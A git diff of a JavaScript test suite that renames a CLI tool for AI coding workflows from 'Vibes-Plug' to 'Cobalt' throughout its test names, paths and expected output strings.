@@ -14,10 +14,10 @@ const execFileAsync = (file, args, options = {}) => {
   return promisify(execFile)(file, args, { maxBuffer: 20 * 1024 * 1024, ...options });
 };
 const __dirname = path.dirname(fileURLToPath(import.meta.url));
-const CLI_PATH = path.resolve(__dirname, '../cli/vibes.mjs');
+const CLI_PATH = path.resolve(__dirname, '../cli/cobalt.mjs');
 const PLUGIN_ROOT = path.resolve(__dirname, '..');
 
-test('Vibes-Plug CLI Test Suite', async (t) => {
+test('Cobalt CLI Test Suite', async (t) => {
   const trackedSnapshots = new Map();
   const trackedPaths = [
     path.join(PLUGIN_ROOT, '.agents', 'graph', 'symbol_graph.json'),
@@ -62,9 +62,9 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
   });
   await t.test('Read-Only CLI Checks (Parallel)', { concurrency: 6 }, async (t) => {
     await Promise.all([
-      t.test('vibes --help should output banner and commands', async () => {
+      t.test('cobalt --help should output banner and commands', async () => {
         const { stdout } = await execFileAsync(process.execPath, [CLI_PATH, '--help']);
-        assert.match(stdout, /Vibes-Plug CLI/);
+        assert.match(stdout, /Cobalt CLI/);
         assert.match(stdout, /sync/);
         assert.match(stdout, /init/);
         assert.match(stdout, /wizard/);
@@ -72,34 +72,34 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
         assert.match(stdout, /recipe/);
       }),
 
-      t.test('vibes version current should return active package version', async () => {
+      t.test('cobalt version current should return active package version', async () => {
         const pkg = JSON.parse(await fs.readFile(path.join(PLUGIN_ROOT, 'package.json'), 'utf8'));
         const { stdout } = await execFileAsync(process.execPath, [CLI_PATH, 'version', 'current']);
         assert.ok(stdout.includes(pkg.version));
       }),
 
-      t.test(`vibes doctor should verify ${ECOSYSTEM_META.skillCount} skills and pass health checks`, async () => {
+      t.test(`cobalt doctor should verify ${ECOSYSTEM_META.skillCount} skills and pass health checks`, async () => {
         const { stdout } = await execFileAsync(process.execPath, [CLI_PATH, 'doctor']);
         assert.match(stdout, /Global skills registry: 1[6-9]\d skills found/);
         assert.match(stdout, /All checks passed/);
       }),
 
-      t.test('vibes search settlement should find agentic-m2m-settlement', async () => {
+      t.test('cobalt search settlement should find agentic-m2m-settlement', async () => {
         const { stdout } = await execFileAsync(process.execPath, [CLI_PATH, 'search', 'settlement']);
         assert.match(stdout, /agentic-m2m-settlement/);
       }),
 
-      t.test('vibes search sidepanel should find browser-extension-mv3-pro', async () => {
+      t.test('cobalt search sidepanel should find browser-extension-mv3-pro', async () => {
         const { stdout } = await execFileAsync(process.execPath, [CLI_PATH, 'search', 'sidepanel']);
         assert.match(stdout, /browser-extension-mv3-pro/);
       }),
 
-      t.test('vibes search spec should find spec-driven-development-expert', async () => {
+      t.test('cobalt search spec should find spec-driven-development-expert', async () => {
         const { stdout } = await execFileAsync(process.execPath, [CLI_PATH, 'search', 'spec']);
         assert.match(stdout, /spec-driven-development-expert/);
       }),
 
-      t.test('vibes recipe list should contain agentic-commerce, frontier-ai, and spec-driven-api', async () => {
+      t.test('cobalt recipe list should contain agentic-commerce, frontier-ai, and spec-driven-api', async () => {
         const { stdout } = await execFileAsync(process.execPath, [CLI_PATH, 'recipe', 'list']);
         assert.match(stdout, /agentic-commerce/);
         assert.match(stdout, /frontier-ai/);
@@ -107,42 +107,42 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
         assert.match(stdout, /ai-stack/);
       }),
 
-      t.test('vibes skill info should display accurate metadata and orchestration', async () => {
+      t.test('cobalt skill info should display accurate metadata and orchestration', async () => {
         const { stdout } = await execFileAsync(process.execPath, [CLI_PATH, 'skill', 'info', 'spec-driven-development-expert']);
         assert.match(stdout, /spec-driven-development-expert/);
         assert.match(stdout, /Roedy Rustam/);
         assert.match(stdout, /api-design-expert/);
       }),
 
-      t.test(`vibes docs should generate ${ECOSYSTEM_META.skillCount} skill ecosystem preview`, async () => {
+      t.test(`cobalt docs should generate ${ECOSYSTEM_META.skillCount} skill ecosystem preview`, async () => {
         const { stdout } = await execFileAsync(process.execPath, [CLI_PATH, 'docs']);
-        assert.match(stdout, /Vibes-Plug Skills Catalog \(1[6-9]\d Skills\)/);
+        assert.match(stdout, /Cobalt Skills Catalog \(1[6-9]\d Skills\)/);
         assert.match(stdout, /agent-evals-benchmark-expert/);
       }),
 
-      t.test('vibes cache status should report deterministic prefix economics', async () => {
+      t.test('cobalt cache status should report deterministic prefix economics', async () => {
         const { stdout } = await execFileAsync(process.execPath, [CLI_PATH, 'cache', 'status']);
-        assert.match(stdout, /Vibes-Plug Deterministic Prompt Cache Status/);
+        assert.match(stdout, /Cobalt Deterministic Prompt Cache Status/);
         assert.match(stdout, /QUALIFIED/);
         assert.match(stdout, /Anthropic Claude/);
         assert.match(stdout, /Google Gemini/);
       }),
 
-      t.test('vibes critic should audit files and report zero violations on clean code', async () => {
+      t.test('cobalt critic should audit files and report zero violations on clean code', async () => {
         const { stdout } = await execFileAsync(process.execPath, [CLI_PATH, 'critic', 'scripts/compile-cache.mjs']);
-        assert.match(stdout, /Vibes-Plug Critic-Validator Report/);
+        assert.match(stdout, /Cobalt Critic-Validator Report/);
         assert.match(stdout, /Score\s+:\s+100\/100/);
         assert.match(stdout, /Verdict\s+:\s+APPROVED/);
       }),
 
-      t.test('vibes visual-audit should audit UI elements and report Pillar 7 rubric', async () => {
+      t.test('cobalt visual-audit should audit UI elements and report Pillar 7 rubric', async () => {
         const { stdout } = await execFileAsync(process.execPath, [CLI_PATH, 'visual-audit', '<button className="rounded-lg border border-border/50 px-4 py-2 hover:bg-muted font-medium tabular-nums">Pay Rp 150.000</button>']);
-        assert.match(stdout, /Vibes-Plug Visual UI Audit Report/);
+        assert.match(stdout, /Cobalt Visual UI Audit Report/);
         assert.match(stdout, /Score\s+:\s+100\/100/);
         assert.match(stdout, /Verdict.*APPROVED/);
       }),
 
-      t.test('vibes bootstrap without args should list all templates including spec-api', async () => {
+      t.test('cobalt bootstrap without args should list all templates including spec-api', async () => {
         try {
           await execFileAsync(process.execPath, [CLI_PATH, 'bootstrap']);
           assert.fail('Should have exited with code 1');
@@ -151,7 +151,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
         }
       }),
 
-      t.test('vibes recipe list should show curated recipes including cloud-native, ai-agent, and fintech', async () => {
+      t.test('cobalt recipe list should show curated recipes including cloud-native, ai-agent, and fintech', async () => {
         const { stdout } = await execFileAsync(process.execPath, [CLI_PATH, 'recipe', 'list']);
         assert.match(stdout, /cloud-native/);
         assert.match(stdout, /ai-agent/);
@@ -164,7 +164,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
     ]);
   });
 
-  await t.test('vibes init should generate concrete PRD, BLUEPRINT, and PROGRESS', async () => {
+  await t.test('cobalt init should generate concrete PRD, BLUEPRINT, and PROGRESS', async () => {
     const tempDir = await fs.mkdtemp(path.join(os.tmpdir(), 'vibes-test-'));
     const testProjectName = 'test-sample-app';
     try {
@@ -185,13 +185,13 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
   await t.test('vibes-guard reusable GitHub Action should exist with valid schema', async () => {
     const actionYamlPath = path.resolve(__dirname, '../.github/actions/vibes-guard/action.yml');
     const content = await fs.readFile(actionYamlPath, 'utf8');
-    assert.match(content, /Vibes-Plug Sovereign Guard/);
+    assert.match(content, /Cobalt Sovereign Guard/);
     assert.match(content, /using:\s*'composite'/);
     assert.match(content, /inputs:/);
     assert.match(content, /check-anti-slop/);
   });
 
-  await t.test('vibes sandbox should execute pure code and reject forbidden primitives', async () => {
+  await t.test('cobalt sandbox should execute pure code and reject forbidden primitives', async () => {
     const { stdout: passOut } = await execFileAsync(process.execPath, [CLI_PATH, 'sandbox', '1 + 2 * 3']);
     assert.match(passOut, /Status\s+:\s+✅ SUCCESS/);
     assert.match(passOut, /Return Value\s+:\s+7/);
@@ -201,7 +201,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
     assert.match(failOut, /Security Violation/);
   });
 
-  await t.test('vibes swarm:dispatch should concurrently dispatch workers with synthesis', async () => {
+  await t.test('cobalt swarm:dispatch should concurrently dispatch workers with synthesis', async () => {
     const { stdout } = await execFileAsync(process.execPath, [CLI_PATH, 'swarm:dispatch', 'Build payment checkout']);
     assert.match(stdout, /Swarm Dispatcher/);
     assert.match(stdout, /Dispatching task/);
@@ -209,7 +209,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
     assert.match(stdout, /APPROVED/);
   });
 
-  await t.test('vibes finops should report token economics, record telemetry, and reset', async () => {
+  await t.test('cobalt finops should report token economics, record telemetry, and reset', async () => {
     const { stdout: statusOut } = await execFileAsync(process.execPath, [CLI_PATH, 'finops', 'status']);
     assert.match(statusOut, /Local FinOps & Token Savings Tracker/);
     assert.match(statusOut, /Estimated Financial Savings/);
@@ -225,7 +225,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
     assert.match(recordOut, /Claude Savings/);
 
     const { stdout: exportMdOut } = await execFileAsync(process.execPath, [CLI_PATH, 'finops', 'export', '--format', 'markdown']);
-    assert.match(exportMdOut, /Vibes-Plug FinOps & Token Economics Report/);
+    assert.match(exportMdOut, /Cobalt FinOps & Token Economics Report/);
     assert.match(exportMdOut, /KV-Cache Hit Ratio/);
 
     const { stdout: exportCsvOut } = await execFileAsync(process.execPath, [CLI_PATH, 'finops', 'export', '--format', 'csv']);
@@ -235,14 +235,14 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
     assert.match(resetOut, /reset to zero/);
   });
 
-  await t.test('vibes doctor --fix should run health checks and auto-remediate environment', async () => {
+  await t.test('cobalt doctor --fix should run health checks and auto-remediate environment', async () => {
     const { stdout } = await execFileAsync(process.execPath, [CLI_PATH, 'doctor', '--fix']);
-    assert.match(stdout, /Vibes-Plug Doctor/);
+    assert.match(stdout, /Cobalt Doctor/);
     assert.match(stdout, /auto-fix enabled/);
     assert.match(stdout, /All checks passed/);
   });
 
-  await t.test('vibes graph:build, vibes graph:query, and vibes graph:search should index, locate, and hybrid search symbols', async () => {
+  await t.test('cobalt graph:build, cobalt graph:query, and cobalt graph:search should index, locate, and hybrid search symbols', async () => {
     const { stdout: buildOut } = await execFileAsync(process.execPath, [CLI_PATH, 'graph:build']);
     assert.match(buildOut, /Building Codebase AST Symbol Knowledge Graph/);
     assert.match(buildOut, /Symbol Knowledge Graph built/);
@@ -259,33 +259,33 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
     assert.match(searchOut, /Vector/);
   });
 
-  await t.test('vibes pr:review should audit code diffs or files and generate PR markdown report', async () => {
+  await t.test('cobalt pr:review should audit code diffs or files and generate PR markdown report', async () => {
     const { stdout } = await execFileAsync(process.execPath, [CLI_PATH, 'pr:review', 'scripts/graphrag-indexer.mjs']);
-    assert.match(stdout, /Vibes-Plug PR Review Report/);
+    assert.match(stdout, /Cobalt PR Review Report/);
     assert.match(stdout, /Files Reviewed/);
     assert.match(stdout, /APPROVED/);
   });
 
-  await t.test('vibes heal should execute tests and report zero failures on healthy commands', async () => {
+  await t.test('cobalt heal should execute tests and report zero failures on healthy commands', async () => {
     const { stdout } = await execFileAsync(process.execPath, [CLI_PATH, 'heal', 'node -v']);
-    assert.match(stdout, /Vibes-Plug Autonomous Self-Healer/);
+    assert.match(stdout, /Cobalt Autonomous Self-Healer/);
     assert.match(stdout, /All test suites and checks passed with 0 failures/);
   });
 
-  await t.test('vibes registry list should display skills catalog with category and version', async () => {
+  await t.test('cobalt registry list should display skills catalog with category and version', async () => {
     const { stdout } = await execFileAsync(process.execPath, [CLI_PATH, 'registry', 'list']);
-    assert.match(stdout, /Vibes-Plug Skill Registry Catalog/);
+    assert.match(stdout, /Cobalt Skill Registry Catalog/);
     assert.match(stdout, /skills found/);
     assert.match(stdout, /spec-driven-development-expert/);
   });
 
-  await t.test('vibes registry search should find skills matching query', async () => {
+  await t.test('cobalt registry search should find skills matching query', async () => {
     const { stdout } = await execFileAsync(process.execPath, [CLI_PATH, 'registry', 'search', 'payment']);
     assert.match(stdout, /Search results for "payment"/);
     assert.match(stdout, /payment-gateway-expert/);
   });
 
-  await t.test(`vibes registry pack should audit custom skill against ${ECOSYSTEM_META.skillCount} gold standards`, async () => {
+  await t.test(`cobalt registry pack should audit custom skill against ${ECOSYSTEM_META.skillCount} gold standards`, async () => {
     const { stdout } = await execFileAsync(process.execPath, [CLI_PATH, 'registry', 'pack', 'skills/spec-driven-development-expert']);
     assert.match(stdout, /Skill validated and packaged successfully/);
     assert.match(stdout, /"goldStandardCompliant":\s*true/);
@@ -296,35 +296,35 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
     const pkgPath = path.resolve(__dirname, '../extensions/vscode/package.json');
     const raw = await fs.readFile(pkgPath, 'utf8');
     const pkg = JSON.parse(raw);
-    assert.equal(pkg.name, 'vibes-plug-companion');
+    assert.equal(pkg.name, 'cobalt-companion');
     const rootPkg = JSON.parse(await fs.readFile(path.join(PLUGIN_ROOT, 'package.json'), 'utf8'));
     assert.equal(pkg.version, rootPkg.version);
     assert.equal(pkg.contributes.commands.length >= 6, true);
     assert.ok(pkg.contributes.configuration.properties['vibes.studioPort']);
   });
 
-  await t.test('vibes package:vscode should build a zero-dependency .vsix package', async () => {
+  await t.test('cobalt package:vscode should build a zero-dependency .vsix package', async () => {
     const { stdout } = await execFileAsync(process.execPath, [CLI_PATH, 'package:vscode', '--dry-run']);
-    assert.match(stdout, /Vibes-Plug VS Code & Cursor Extension Packager/);
+    assert.match(stdout, /Cobalt VS Code & Cursor Extension Packager/);
     assert.match(stdout, /Extension Package Built Successfully/);
     assert.match(stdout, /(?:12|15) contributed commands/);
     assert.match(stdout, /DRY-RUN/);
   });
 
-  await t.test('vibes mcp:setup should detect client paths and generate valid json snippet', async () => {
+  await t.test('cobalt mcp:setup should detect client paths and generate valid json snippet', async () => {
     const { stdout: dryOut } = await execFileAsync(process.execPath, [CLI_PATH, 'mcp:setup', '--dry-run']);
-    assert.match(dryOut, /Vibes-Plug MCP Client Auto-Configurator/);
+    assert.match(dryOut, /Cobalt MCP Client Auto-Configurator/);
     assert.match(dryOut, /Claude Desktop/);
     assert.match(dryOut, /Cursor IDE/);
 
     const { stdout: printOut } = await execFileAsync(process.execPath, [CLI_PATH, 'mcp', 'setup', '--print']);
-    assert.match(printOut, /vibes-plug-mcp/);
+    assert.match(printOut, /cobalt-mcp/);
     assert.match(printOut, /mcp-server\.mjs/);
   });
 
-  await t.test('vibes bridge status and sync should manage cross-IDE synchronization', async () => {
+  await t.test('cobalt bridge status and sync should manage cross-IDE synchronization', async () => {
     const { stdout } = await execFileAsync(process.execPath, [CLI_PATH, 'bridge', 'status']);
-    assert.match(stdout, /Vibes-Plug Universal Cross-IDE State Bridge/);
+    assert.match(stdout, /Cobalt Universal Cross-IDE State Bridge/);
     assert.match(stdout, /Anthropic Claude Code/);
     assert.match(stdout, /Cursor IDE/);
     assert.match(stdout, /OpenAI Codex/);
@@ -340,21 +340,21 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
       assert.equal(cursorRuleExists, true);
 
       const { stdout: bundleOut } = await execFileAsync(process.execPath, [CLI_PATH, 'bridge', 'bundle', '--dir', tempBridgeDir]);
-      assert.match(bundleOut, /Vibes-Plug (Universal|Sovereign) Context Bundle/i);
+      assert.match(bundleOut, /Cobalt (Universal|Sovereign) Context Bundle/i);
     } finally {
       await fs.rm(tempBridgeDir, { recursive: true, force: true, maxRetries: 5, retryDelay: 100 });
     }
   });
 
-  await t.test('vibes learn should synthesize gold-standard skill without placeholders', async () => {
+  await t.test('cobalt learn should synthesize gold-standard skill without placeholders', async () => {
     const { stdout } = await execFileAsync(process.execPath, [CLI_PATH, 'learn', 'trpc-v11', '--dry-run']);
-    assert.match(stdout, /Vibes-Plug Autonomous Skill Synthesizer/);
+    assert.match(stdout, /Cobalt Autonomous Skill Synthesizer/);
     assert.match(stdout, /Skill synthesized successfully/);
     assert.match(stdout, /trpc-v11-expert/);
     assert.match(stdout, /Verified 100% complete with 0 placeholders/);
   });
 
-  await t.test('vibes sandbox --verify and verify-gate should validate candidate code pre-disk', async () => {
+  await t.test('cobalt sandbox --verify and verify-gate should validate candidate code pre-disk', async () => {
     const { stdout: passOut } = await execFileAsync(process.execPath, [CLI_PATH, 'verify-gate', 'export const multiply = (a, b) => a * b;']);
     assert.match(passOut, /Pre-Disk Verification Gate/);
     assert.match(passOut, /APPROVED/);
@@ -365,7 +365,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
     assert.match(sandboxVerifyOut, /APPROVED/);
   });
 
-  await t.test('vibes swarm:bus should report active swarms and broadcast telemetry', async () => {
+  await t.test('cobalt swarm:bus should report active swarms and broadcast telemetry', async () => {
     const { stdout: statusOut } = await execFileAsync(process.execPath, [CLI_PATH, 'swarm:bus', 'status']);
     assert.match(statusOut, /Real-Time Swarm Concurrency Bus/);
     assert.match(statusOut, /Active Swarms/);
@@ -398,7 +398,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
     try {
       const htmlRes = await fetch(url);
       const htmlText = await htmlRes.text();
-      assert.match(htmlText, /VibesPlug Pro Studio/);
+      assert.match(htmlText, /Cobalt Pro Studio/);
       assert.match(htmlText, new RegExp(`${ECOSYSTEM_META.skillCount}-Skill Swarm Architecture`));
       assert.match(htmlText, /Remote Model Context Protocol/);
 
@@ -556,7 +556,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
       const criticApiRes = await fetch(`${url}/api/critic/validate`, {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ target: 'cli/vibes.mjs' })
+        body: JSON.stringify({ target: 'cli/cobalt.mjs' })
       });
       const criticApiData = await criticApiRes.json();
       assert.equal(criticApiRes.status, 200);
@@ -570,7 +570,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
         headers: { 'Content-Type': 'application/json' },
         body: JSON.stringify({
           tool: 'vibes_critic_validate',
-          arguments: { target: 'cli/vibes.mjs' }
+          arguments: { target: 'cli/cobalt.mjs' }
         })
       });
       const mcpCriticData = await mcpCriticRes.json();
@@ -970,7 +970,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
         const bridgeBundleRes = await fetch(`${url}/api/bridge/bundle?dir=${encodeURIComponent(testBridgeDir)}`);
         const bridgeBundleText = await bridgeBundleRes.text();
         assert.equal(bridgeBundleRes.status, 200);
-        assert.match(bridgeBundleText, /Vibes-Plug (Universal|Sovereign) Context Bundle/i);
+        assert.match(bridgeBundleText, /Cobalt (Universal|Sovereign) Context Bundle/i);
       } finally {
         await fs.rm(testBridgeDir, { recursive: true, force: true });
       }
@@ -1312,7 +1312,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
     }
   });
 
-  await t.test('vibes bench should run performance benchmark suite and meet SLA budgets', async () => {
+  await t.test('cobalt bench should run performance benchmark suite and meet SLA budgets', async () => {
     const { stdout } = await execFileAsync(process.execPath, [CLI_PATH, 'bench', '--json']);
     const parsed = JSON.parse(stdout);
     assert.equal(parsed.itemsTested, 7);
@@ -1321,7 +1321,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
     assert.equal(parsed.results.length, 7);
   });
 
-  await t.test('vibes hooks should inspect, install, and remove pre-commit gate in git repository', async () => {
+  await t.test('cobalt hooks should inspect, install, and remove pre-commit gate in git repository', async () => {
     const tempTestRepo = path.join(PLUGIN_ROOT, '.agents', 'scratch', 'test-git-hooks-repo');
     await fs.mkdir(path.join(tempTestRepo, '.git'), { recursive: true });
 
@@ -1338,7 +1338,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
       // Verify installed status
       const { stdout: statusInstalled } = await execFileAsync(process.execPath, [CLI_PATH, 'hooks', 'status'], { cwd: tempTestRepo });
       assert.match(statusInstalled, /Hook Installed\s+:\s+Yes/);
-      assert.match(statusInstalled, /Managed by Vibes\s+:\s+Yes/);
+      assert.match(statusInstalled, /Managed by Cobalt\s+:\s+Yes/);
 
       // 3. Remove pre-commit hook
       const { stdout: removeOut } = await execFileAsync(process.execPath, [CLI_PATH, 'hooks', 'remove'], { cwd: tempTestRepo });
@@ -1352,7 +1352,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
     }
   });
 
-  await t.test('vibes budget should evaluate complexity score and allocate calibrated thinking tokens', async () => {
+  await t.test('cobalt budget should evaluate complexity score and allocate calibrated thinking tokens', async () => {
     // 1. Simple task (speed / 1024 tokens)
     const { stdout: speedOut } = await execFileAsync(process.execPath, [CLI_PATH, 'budget', 'Fix typo in documentation', '--json']);
     const speedData = JSON.parse(speedOut);
@@ -1372,7 +1372,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
     assert.ok(deepData.autoBoundSkills.length > 0);
   });
 
-  await t.test('vibes drift should monitor ecosystem framework drift, graph integrity, and skill health', async () => {
+  await t.test('cobalt drift should monitor ecosystem framework drift, graph integrity, and skill health', async () => {
     // 1. Full ecosystem scan
     const { stdout: fullOut } = await execFileAsync(process.execPath, [CLI_PATH, 'drift', '--json']);
     const fullData = JSON.parse(fullOut);
@@ -1391,10 +1391,10 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
     assert.ok(singleData.inDegree > 10);
   });
 
-  await t.test('vibes monitor should provide terminal dashboard snapshot and JSON telemetry', async () => {
+  await t.test('cobalt monitor should provide terminal dashboard snapshot and JSON telemetry', async () => {
     // 1. Snapshot mode
     const { stdout: snapOut } = await execFileAsync(process.execPath, [CLI_PATH, 'monitor', '--once']);
-    assert.match(snapOut, /VIBES-PLUG SOVEREIGN COCKPIT/);
+    assert.match(snapOut, /COBALT SOVEREIGN COCKPIT/);
     assert.match(snapOut, /Ecosystem Health/);
     assert.match(snapOut, /(100|99\.\d)\/100/);
 
@@ -1408,7 +1408,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
     assert.equal(monitorData.benchmarks.passedCount, 7);
   });
 
-  await t.test('vibes consensus should arbitrate competing drafts and synthesize optimal code', async () => {
+  await t.test('cobalt consensus should arbitrate competing drafts and synthesize optimal code', async () => {
     const testDir = path.join(process.cwd(), '.agents', 'test-consensus');
     await fs.mkdir(testDir, { recursive: true });
 
@@ -1446,7 +1446,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
         '--output',
         outPath
       ]);
-      assert.match(reportOut, /VIBES-PLUG SPECULATIVE MULTI-DRAFT CONSENSUS ARBITER/);
+      assert.match(reportOut, /COBALT SPECULATIVE MULTI-DRAFT CONSENSUS ARBITER/);
       assert.match(reportOut, /Consensus Winner/);
 
       const writtenCode = await fs.readFile(outPath, 'utf8');
@@ -1457,7 +1457,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
     }
   });
 
-  await t.test('vibes detect should analyze workspace dependencies and recommend skills', async () => {
+  await t.test('cobalt detect should analyze workspace dependencies and recommend skills', async () => {
     const testDir = await fs.mkdtemp(path.join(os.tmpdir(), 'vibes-detect-test-'));
     try {
       await fs.writeFile(path.join(testDir, 'package.json'), JSON.stringify({
@@ -1486,7 +1486,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
     }
   });
 
-  await t.test(`vibes skill exec should dispatch deterministic actions across all ${ECOSYSTEM_META.skillCount} skills`, async () => {
+  await t.test(`cobalt skill exec should dispatch deterministic actions across all ${ECOSYSTEM_META.skillCount} skills`, async () => {
     const { stdout: dbOut } = await execFileAsync(process.execPath, [
       CLI_PATH,
       'skill',
@@ -1515,7 +1515,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
     assert.ok(bpRes.telemetry.tokensSaved > 0);
   });
 
-  await t.test('vibes skill chain and slice should execute multi-skill pipelines and compact slices', async () => {
+  await t.test('cobalt skill chain and slice should execute multi-skill pipelines and compact slices', async () => {
     const { stdout: chainOut } = await execFileAsync(process.execPath, [
       CLI_PATH,
       'skill',
@@ -1541,7 +1541,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
     assert.strictEqual(sliceRes.result.domain, 'ai-llm');
   });
 
-  await t.test('vibes skill chain rea-binary-audit-gate and P8 vibes drift:heal should verify REA chain and heal schema drift', async () => {
+  await t.test('cobalt skill chain rea-binary-audit-gate and P8 cobalt drift:heal should verify REA chain and heal schema drift', async () => {
     const { stdout: reaChainOut } = await execFileAsync(process.execPath, [
       CLI_PATH,
       'skill',
@@ -1765,7 +1765,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
     assert.strictEqual(mcpBbPayload.success, true);
     assert.strictEqual(mcpBbPayload.entry.key, 'api:v1:orders');
 
-    // 7. CLI execution check for vibes cache:gemini and vibes budget:gemini
+    // 7. CLI execution check for cobalt cache:gemini and cobalt budget:gemini
     const { stdout: geminiCliOut } = await execFileAsync(process.execPath, [
       CLI_PATH,
       'budget:gemini',
@@ -1843,7 +1843,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
     const workflowRes = await scaffoldCiHealWorkflow(tempDir);
     assert.strictEqual(workflowRes.created, true);
     const workflowContent = await fs.readFile(workflowRes.workflowPath, 'utf8');
-    assert.ok(workflowContent.includes('VibesPlug CI Auto-Healer'));
+    assert.ok(workflowContent.includes('Cobalt CI Auto-Healer'));
     assert.ok(workflowContent.includes('node scripts/self-healer.mjs --apply'));
 
     // 6. Diagnose and Heal Log File Mode
@@ -1877,7 +1877,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
 
     // 1. Codebase Evolution Analysis
     const analysis = await analyzeCodebaseEvolution(PLUGIN_ROOT);
-    assert.strictEqual(analysis.name, 'vibes-plug');
+    assert.strictEqual(analysis.name, 'cobalt');
     assert.ok(analysis.inferredCategory);
     assert.ok(Array.isArray(analysis.frameworks));
 
@@ -1907,7 +1907,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
     assert.ok(evolveRes.markdownBytes > 500);
     assert.ok(evolveRes.ruleSpecs);
 
-    // 4. CLI Execution (vibes evolve --dry-run --json)
+    // 4. CLI Execution (cobalt evolve --dry-run --json)
     const { stdout: cliOut } = await execFileAsync(process.execPath, [
       CLI_PATH,
       'evolve',
@@ -1954,17 +1954,17 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
     assert.strictEqual(ps1Exists, true);
 
     const shContent = await fs.readFile(shPath, 'utf8');
-    assert.ok(shContent.includes('Vibes-Plug Local Installer'));
+    assert.ok(shContent.includes('Cobalt Local Installer'));
     assert.ok(shContent.includes('scripts/install.js --all'));
 
     const ps1Content = await fs.readFile(ps1Path, 'utf8');
-    assert.ok(ps1Content.includes('Vibes-Plug Local Installer'));
+    assert.ok(ps1Content.includes('Cobalt Local Installer'));
     assert.ok(ps1Content.includes('scripts/install.js --all'));
 
     // 2. Programmatic Binary Compilation (Dry Run)
     const bundleRes = await compileStandaloneBinary({ dryRun: true });
     assert.strictEqual(bundleRes.success, true);
-    assert.strictEqual(bundleRes.name, 'vibes');
+    assert.strictEqual(bundleRes.name, 'cobalt');
     assert.ok(bundleRes.checksum);
     assert.ok(bundleRes.output);
 
@@ -1972,7 +1972,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
     const testHash = calculateChecksum(Buffer.from('vibes-sovereign-plug-2026'));
     assert.strictEqual(testHash.length, 64);
 
-    // 4. CLI Execution (vibes package:binary --dry-run --json)
+    // 4. CLI Execution (cobalt package:binary --dry-run --json)
     const { stdout: binCliOut } = await execFileAsync(process.execPath, [
       CLI_PATH,
       'package:binary',
@@ -1982,7 +1982,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
     const binData = JSON.parse(binCliOut);
     assert.strictEqual(binData.success, true);
     assert.strictEqual(binData.dryRun, true);
-    assert.strictEqual(binData.name, 'vibes');
+    assert.strictEqual(binData.name, 'cobalt');
   });
 
   await t.test('A2A Agent Card Generator and RFC-A2A Discovery Protocol', async () => {
@@ -1992,12 +1992,12 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
     // 1. Programmatic Card Synthesis
     const outcome = await generateA2ACard({ save: false });
     assert.strictEqual(outcome.success, true);
-    assert.strictEqual(outcome.card.name, 'vibes-plug-swarm-master');
+    assert.strictEqual(outcome.card.name, 'cobalt-swarm-master');
     assert.ok(outcome.card.capabilities.sharedBlackboard);
     assert.ok(outcome.card.subagents.length >= 8);
     assert.equal(outcome.card.metadata.totalSkillsCount, ECOSYSTEM_META.skillCount);
 
-    // 2. CLI Execution (vibes a2a --json)
+    // 2. CLI Execution (cobalt a2a --json)
     const { stdout: a2aCliOut } = await execFileAsync(process.execPath, [
       CLI_PATH,
       'a2a:card',
@@ -2005,7 +2005,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
       '--no-save'
     ]);
     const a2aData = JSON.parse(a2aCliOut);
-    assert.strictEqual(a2aData.name, 'vibes-plug-swarm-master');
+    assert.strictEqual(a2aData.name, 'cobalt-swarm-master');
     assert.strictEqual(a2aData.protocolVersion, '1.0.0');
 
     // 3. MCP Tool Invocation (vibes_a2a_card)
@@ -2020,7 +2020,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
     });
     assert.ok(mcpA2ACall.result);
     const mcpA2APayload = JSON.parse(mcpA2ACall.result.content[0].text);
-    assert.strictEqual(mcpA2APayload.name, 'vibes-plug-swarm-master');
+    assert.strictEqual(mcpA2APayload.name, 'cobalt-swarm-master');
     assert.ok(mcpA2APayload.subagents.some(a => a.id === 'fintech-payment-sentinel'));
     assert.ok(mcpA2APayload.subagents.some(a => a.id === 'reverse-security-auditor'));
     assert.strictEqual(mcpA2APayload.subagents.length, 9);
@@ -2211,7 +2211,7 @@ test('Vibes-Plug CLI Test Suite', async (t) => {
     assert.ok(visData.fixCount >= 1);
   });
 
-  await t.test('vibes telemetry should report status and toggle opt-in preferences', async () => {
+  await t.test('cobalt telemetry should report status and toggle opt-in preferences', async () => {
     const { stdout: statusOut } = await execFileAsync(process.execPath, [CLI_PATH, 'telemetry', 'status']);
